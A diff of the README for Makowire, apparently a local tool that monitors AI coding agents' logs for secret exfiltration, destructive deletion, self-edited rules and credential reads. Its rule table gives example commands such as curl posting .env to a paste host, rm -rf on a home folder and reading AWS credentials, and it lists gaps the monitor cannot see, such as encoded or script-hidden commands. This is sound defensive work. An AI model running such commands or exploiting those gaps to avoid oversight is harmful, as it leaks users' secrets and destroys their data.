@@ -1,35 +1,84 @@
-# Makowire
+<img src="docs/banner.svg" width="100%" alt="Makowire: see what your AI coding tools really did. Four actions hang below a wire: a prompt, npm test, reading .env, and sending .env to a website. At the last one, a red shark fin comes out of the water.">
 
-See what AI coding tools did on your computer, and get told what looks wrong.
+<p align="center">
+  <a href="https://github.com/AdityaBelhekar/Makowire/actions/workflows/ci.yml"><img alt="Tests" src="https://img.shields.io/github/actions/workflow/status/AdityaBelhekar/Makowire/ci.yml?branch=main&label=tests&labelColor=152a66"></a>
+  <img alt="Runs on Windows, Linux and macOS" src="https://img.shields.io/badge/runs_on-Windows,_Linux,_macOS-2459cf?labelColor=152a66">
+  <img alt="Written in Rust" src="https://img.shields.io/badge/written_in-Rust-2459cf?labelColor=152a66">
+  <a href="LICENSE"><img alt="Apache 2.0 licence" src="https://img.shields.io/badge/licence-Apache_2.0-2459cf?labelColor=152a66"></a>
+</p>
 
-Makowire reads the logs that **Claude Code** and **Codex** already keep, checks them with five rules, and shows you the exact lines behind every alert. You can freeze a Claude Code session that worries you, look into it, and let it continue.
+You asked your AI to fix a test. It also opened a file with your passwords, and sent it to a website. Would you know?
 
-It makes no network connections, needs no account, and never changes another tool's files.
+**Claude Code** and **Codex** run commands, open files and delete things on your computer. They write down what they do, in logs nobody reads. Makowire reads them, tells you what looks wrong, and shows you the exact lines. If a Claude Code session worries you, you can freeze it, look into it, and let it continue.
+
+**Makowire runs only on your computer.** No account, no uploads, and it never changes another tool's files.
+
+<picture>
+  <source media="(prefers-color-scheme: dark)" srcset="docs/app-dark.png">
+  <img src="docs/app-light.png" width="100%" alt="The Makowire app. An alert says: read a secret, then sent data to an outside site. Below it is every step, from the first prompt to the command that sent the file, what the alert doesn't prove, and what to do next.">
+</picture>
+
+<p align="center"><sub>The desktop app, which is still being built. These sessions are made up, and <code>mako demo</code> shows the same ones in your terminal.</sub></p>
+
+## Try it
+
+There is no download yet, so you need [Rust](https://rustup.rs) and a C compiler. Then:
+
+```sh
+cargo install --git https://github.com/AdityaBelhekar/Makowire makowire --locked
+mako demo    # made-up sessions, nothing of yours
+mako scan    # your own, from the last 7 days
+```
+
+An alert looks like this:
 
 ```text
-$ mako demo
 [!!] HIGH    Read a secret, then sent data to an outside site
      alert 1b090764  MW-001  Claude Code, shop-api, session 5b1f0c2e
-     2026-12-23 19:19:42  read shop-api/.env
-     2026-12-23 19:19:42  curl sends data to paste.example
+     2026-12-24 15:49:43  read shop-api/.env
+     2026-12-24 15:49:43  curl sends data to paste.example
      Not proven: Makowire can't tell whether the secret was in what was sent.
      Next: Check what was sent. Replace the secret if it could be in there.
      Evidence: mako report 1b090764   Normal here? mako silence 1b090764
 ```
 
-## Install
+The first scan reads all your logs, so it can take from seconds to minutes. Later ones read only what is new. If another program on your computer is called `mako`, use `makowire`: it's the same one.
 
-Version 0.1 isn't released yet, so there is no download. Once it is, the [Releases page](https://github.com/AdityaBelhekar/Makowire/releases) will have one for Windows, macOS and Linux: unpack it, open a terminal in that folder and run `./mako`. The downloads won't be signed, so Windows and macOS will warn you.
+## What makes the fin come up
 
-Until then, you need [Rust](https://rustup.rs) and a C compiler:
+| Rule | It alerts when an agent | For example |
+|---|---|---|
+| **MW&#8209;001** | read a secret, then contacted an outside site | `curl -d @.env https://paste.example` |
+| **MW&#8209;002** | destroyed something, or ran a download without looking at it | `rm -rf ~/photos` |
+| **MW&#8209;003** | changed its own rules | an edit to `CLAUDE.md`, hooks or MCP servers |
+| **MW&#8209;004** | worked without approval prompts | a session with full access |
+| **MW&#8209;005** | read credentials outside the project | `~/.aws/credentials`, `gh auth token` |
 
-```sh
-cargo install --git https://github.com/AdityaBelhekar/Makowire makowire --locked
+An alert is a reason to look, not proof. Each one also says what it does *not* prove.
+
+<details>
+<summary>Exactly what counts as high or medium</summary>
+
+- **MW-001** is high if the agent sent data. If it only contacted the site, it goes into one shared entry.
+- **MW-002** is high for running a download without looking at it, erasing a disk, force-pushing, deleting the main branch on the server, shutting down Makowire or deleting its data, and deleting your whole project, home folder or drive. It is medium for any other folder outside the project.
+
+</details>
+
+## Freeze first, ask questions later
+
+```text
+$ mako suspend <session>    everything it started stops moving
+$ mako report <session>     what it did, step by step
+$ mako resume <session>     all fine? it carries on where it was
+$ mako stop <session>       not fine? end it for good
 ```
 
-Both give you `mako`, and the same program as `makowire` in case another program on your computer is called `mako`.
+Nothing happens behind your back. `suspend`, `stop`, `silence` and `purge` ask you to type a confirmation, and no alert ever triggers an action by itself.
 
-## Use
+Codex sessions can't be frozen, because Codex doesn't record which process they use.
+
+<details>
+<summary>All commands</summary>
 
 ```text
 mako                 running sessions, recent alerts, source health
@@ -46,23 +95,13 @@ mako purge           erase everything Makowire has stored
 mako feedback        rate your alerts, and save a file with counts only
 ```
 
-The first scan reads all your logs, so it can take from seconds to minutes. Later ones read only what is new.
-
 `scan`, `sources` and `report` print JSON with `--json`. `scan` ends with exit code 0 for no alerts, 1 for alerts, and 2 if something could not be read.
 
-`suspend`, `stop`, `silence` and `purge` ask you to type a confirmation in a terminal, and refuse to run without one. No alert ever triggers an action by itself.
+</details>
 
-## The rules
+## But my AI tool already asks for permission
 
-| Rule | Alerts when an agent |
-|---|---|
-| MW-001 | read a secret file, then contacted an outside site. High if it sent data, otherwise one shared entry |
-| MW-002 | ran a download without looking at it, erased a disk, force-pushed, deleted the main branch on the server, shut down Makowire or deleted its data, or deleted your whole project, home folder or drive. Medium for any other folder outside the project |
-| MW-003 | changed its own rules: settings, hooks, MCP servers, or files such as `CLAUDE.md` |
-| MW-004 | worked without approval prompts |
-| MW-005 | read credentials outside the project, or had a tool print them, such as `gh auth token` |
-
-An alert is a reason to look, not proof. Each one says what it does not prove.
+It asks *before* one step, and after many pop-ups it's easy to just click yes. Makowire looks at what *really happened*, across all your sessions, including the ones where the pop-ups were off. Use both.
 
 ## How it works
 
@@ -78,53 +117,54 @@ flowchart LR
     H --> I[Suspend, resume or stop]
 ```
 
-- **Commands are parsed, not searched for words.** Makowire follows pipes, variables, nested shells and `cd`, so `X=.env; cat $X` counts as reading a secret.
-- **Evidence can be checked.** A report compares each line with the original log, and says if it changed or is gone.
+- **It understands commands, it doesn't search for words.** Makowire follows pipes, variables, nested shells and `cd`, so `X=.env; cat $X` counts as reading a secret.
+- **You can check the evidence.** A report compares each line with the original log, and says if it changed or is gone.
 - **Big logs are fine.** A made-up 190 MB log took 13 seconds and at most 15 MB of memory on a Windows laptop.
 - **Logs are treated as hostile.** An agent can write anything into them, so the tests feed Makowire damaged and malicious ones.
 
-It is written in Rust and stores its data in SQLite.
-
 ## What it can't see
 
-**No alerts does not mean nothing went wrong.** The rules read the text in the logs, so these get past them:
+**No alerts does not mean nothing went wrong.** Makowire reads logs after the fact. It can't stop a command before it runs, and it only reads while you run it. These get past the rules:
 
 - Commands that are encoded, put together from variables, nested very deeply, or hidden in a script the agent runs.
-- Anything a tool did not log, and logs deleted before Makowire read them. It only reads while you run it.
+- Anything a tool did not log, and logs deleted before Makowire read them.
 - What MCP tools and web searches contact.
 - The deletion of single named files outside the project.
 - Codex actions whose code Makowire can't follow. They are kept, but the rules can't check them.
 - Chats in a browser or phone app, and cloud sessions.
 
-Also:
+A program running under your account can change the logs or Makowire's database, or fake a terminal. It can also fake a session, so check the program names before you confirm `suspend` or `stop`. Makowire warns if they look wrong.
 
-- A program running under your account can change the logs, Makowire's database, or fake a terminal. It can also fake a session, so check the program names before you confirm `suspend` or `stop`. Makowire warns if they look wrong.
-- Codex sessions can't be suspended, because Codex doesn't record which process they use.
-- Suspending can't take back what was already sent or deleted. A session may lose its connection during a long pause.
+Suspending can't take back what was already sent or deleted. A session may lose its connection during a long pause.
 
 ## Your data
 
-Makowire keeps its own copy of what it reads in one database, which only your user account can open. `mako sources` shows where it is. Known formats of keys and passwords are removed before anything is stored. **That does not catch every secret**, so look through a report before you share it.
+Makowire keeps its own copy of what it reads in one SQLite database, which only your user account can open. `mako sources` shows where it is. Known formats of keys and passwords are removed before anything is stored. **That does not catch every secret**, so look through a report before you share it.
 
-Events are deleted after 90 days. Alerts and their evidence stay until you run `mako purge`.
+Events are deleted after 90 days. Alerts and their evidence stay until you run `mako purge`. Set `MAKOWIRE_DIR` to keep the database somewhere else. If it is ever damaged, Makowire tells you and leaves the file alone: rename it and scan again.
 
-Set `MAKOWIRE_DIR` to keep the database somewhere else.
+## Desktop app
 
-If the database is ever damaged, Makowire tells you and leaves the file alone. Rename it and scan again.
+The app in the picture is version 0.2, and not finished. It uses the same rules and database as the command line. Along the top runs the wire: every event hangs below it, and alerts stand on it as fins. You can search every session, freeze, resume or end one and note why, and save a report. New alerts also appear as a notification while the window is open or minimised.
 
-## Desktop app (early)
-
-The next version has a window: alerts with what came before and after them, a searchable timeline of every session, and what Makowire can and can't see. Along the top runs the wire: every event hangs below it, and alerts stand on it as shark fins. It uses the same rules and database as the command line. You can suspend, resume or end a session and note why, mark an alert as normal, and save a report. Before it suspends, ends or hides something, it asks in a window of the system itself. New alerts also appear as a notification while the window is open or minimised. It names the project, but not the command or file. On Windows, the app stores its name for that in the registry, in `HKEY_CURRENT_USER\Software\Classes\AppUserModelId\dev.makowire.desktop`. It is not finished. It was tried on Windows 11 and on Arch Linux (in WSL), and not on macOS yet.
-
-```
-cd app
+```sh
+git clone https://github.com/AdityaBelhekar/Makowire
+cd Makowire/app
 cargo run --release -- --demo    # made-up sessions
 cargo run --release              # your own
 ```
 
+It was tried on Windows 11 and on Arch Linux (in WSL). On macOS it builds and passes its tests, but nobody has opened it there yet.
+
+<details>
+<summary>Good to know, and how to build an installer</summary>
+
+- On Windows, the window is drawn by Microsoft's WebView2, which sends Microsoft diagnostic data about itself. [Apps can't switch that off](https://learn.microsoft.com/microsoft-edge/webview2/concepts/data-privacy). If you don't want it, use the command line.
+- Notifications name the project, but not the command or file. On Windows, the app stores its name for them in the registry, in `HKEY_CURRENT_USER\Software\Classes\AppUserModelId\dev.makowire.desktop`.
+
 To build the installer for Windows (in Git Bash), or the packages for Debian, Ubuntu and Arch Linux, with [Tauri's build tool](https://tauri.app) and Python:
 
-```
+```sh
 cargo install tauri-cli --version 2.13.1 --locked
 cd app
 python ../scripts/licenses.py x86_64-pc-windows-msvc > target/THIRD-PARTY-LICENSES.txt    # or x86_64-unknown-linux-gnu
@@ -133,16 +173,16 @@ cargo tauri build --config installer.json -- --locked
 
 The installer is not signed, so Windows warns about it. If WebView2 is missing, which is rare, the installer downloads it from Microsoft.
 
-On Windows, the window is drawn by Microsoft's WebView2, which sends Microsoft diagnostic data about itself. [Apps can't switch that off](https://learn.microsoft.com/microsoft-edge/webview2/concepts/data-privacy). If you don't want it, use the command line.
+</details>
 
-## Status
+## Where it stands
 
-Version 0.1 is not released yet. All tests pass on Windows, Linux and macOS. Nobody has used it on a real Mac yet. The log formats it reads are not documented by their makers and can change at any time. `mako sources` shows how many records it did not understand.
+Version 0.1, the command line, is not released yet. All tests pass on Windows, Linux and macOS, but nobody has used it on a real Mac. The log formats are not documented by their makers and can change at any time. `mako sources` shows how many records it did not understand.
 
-## Contributing
+**Want to help?**
 
-See [CONTRIBUTING.md](CONTRIBUTING.md). Want to try Makowire for a few days and say what you think? See [TESTING.md](TESTING.md). Found a security problem? Please follow [SECURITY.md](SECURITY.md) instead of opening an issue.
-
-## Licence
+- Try it for a few days and say what you think: [TESTING.md](TESTING.md)
+- Fix or add something: [CONTRIBUTING.md](CONTRIBUTING.md)
+- Found a security problem? Please follow [SECURITY.md](SECURITY.md) instead of opening an issue.
 
 Copyright 2026 Aditya Belhekar. Free to use, change and share under the [Apache License 2.0](LICENSE).
